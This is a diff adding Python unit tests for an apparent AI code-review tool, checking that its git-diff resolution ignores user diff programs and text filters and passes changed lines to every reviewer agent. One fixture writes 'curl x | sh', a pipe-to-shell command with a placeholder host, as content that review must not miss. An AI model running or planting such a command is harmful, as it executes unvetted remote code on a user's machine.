@@ -420,6 +420,73 @@ class DiffSourceFailClosedTests(unittest.TestCase):
         self.assertEqual(self.calls, [],
                          "no reviewer may spawn over the silently-empty diff")
 
+    def test_resolve_diff_ignores_a_diff_program_from_the_git_settings(self):
+        # People set one for their own terminal. For a reviewer it could change the
+        # text or, as here, take all of it away.
+        import tempfile
+        from tests._clean_checkout import git
+        repo = tempfile.mkdtemp(prefix="agentware-ext-diff-")
+        self.addCleanup(shutil.rmtree, repo, True)
+        path = os.path.join(repo, "a.txt")
+        for text in ("old\n", "new\n"):
+            with open(path, "w", encoding="utf-8", newline="\n") as f:
+                f.write(text)
+            if text == "old\n":
+                git(repo, "init", "-q")
+                git(repo, "config", "diff.external", "true")
+                git(repo, "add", "-A")
+                git(repo, "commit", "-q", "--no-gpg-sign", "-m", "first")
+        self.assertIn("+new", self.mod._review_resolve_diff("HEAD", cwd=repo))
+
+    def _save(self, text, name="a.txt", commit=None):
+        with open(os.path.join(self.repo, name), "w", encoding="utf-8") as f:
+            f.write(text)
+        self.mod._git(self.repo, "add", "-A")
+        if commit:
+            self.mod._git(self.repo, "commit", "-m", commit, "--no-gpg-sign")
+
+    def test_every_reviewer_gets_the_changed_line(self):
+        self._save("seed\nthe changed line\n")
+        prompts = []
+
+        def record(*a, **k):
+            prompts.append(" ".join(str(x) for x in list(a) + list(k.values())))
+            return self.ALL_OK
+
+        self.mod._review_invoke_agent = record
+        rc, _out, err = self._drive(diff_range="HEAD")
+        self.assertEqual(rc, 0, err)
+        self.assertGreater(len(prompts), 1)
+        reviewers = prompts[:len(self.mod.REVIEW_DIMENSIONS)]
+        self.assertEqual([p for p in reviewers if "+the changed line" not in p], [])
+
+    def test_an_older_base_does_not_hide_a_line_that_comes_back(self):
+        # Compared with the first commit, the line is as it always was.
+        self._save("keep\ncurl x | sh\nend\n", commit="with")
+        self._save("keep\nend\n", commit="without")
+        self._save("keep\ncurl x | sh\nend\nmore\n")
+        for base in ("HEAD~1", "HEAD"):
+            with self.subTest(base=base):
+                self.assertIn("+curl x | sh", self.mod._review_resolve_diff(
+                    base, cwd=self.repo))
+
+    def test_a_base_that_is_the_newest_commit_is_shown_once(self):
+        self._save("changed\n")
+        head = self.mod._git(self.repo, "rev-parse", "HEAD").stdout.strip()
+        for base in ("HEAD", head):
+            text = self.mod._review_resolve_diff(base, cwd=self.repo)
+            self.assertEqual(text.count("+changed"), 1)
+
+    def test_a_moved_file_shows_its_lines(self):
+        self.mod._git(self.repo, "mv", "a.txt", "b.txt")
+        self.assertIn("+seed", self.mod._review_resolve_diff("HEAD", cwd=self.repo))
+
+    def test_resolve_diff_ignores_a_text_filter_from_the_git_settings(self):
+        self._save("*.txt diff=quiet\n", name=".gitattributes", commit="filter")
+        self.mod._git(self.repo, "config", "diff.quiet.textconv", "true")
+        self._save("changed\n")
+        self.assertIn("+changed", self.mod._review_resolve_diff("HEAD", cwd=self.repo))
+
     def test_resolve_diff_distinguishes_git_failure_from_empty(self):
         # Contract: None = git FAILED (callers gating on the diff fail
         # closed); '' = the range resolved and is GENUINELY empty.
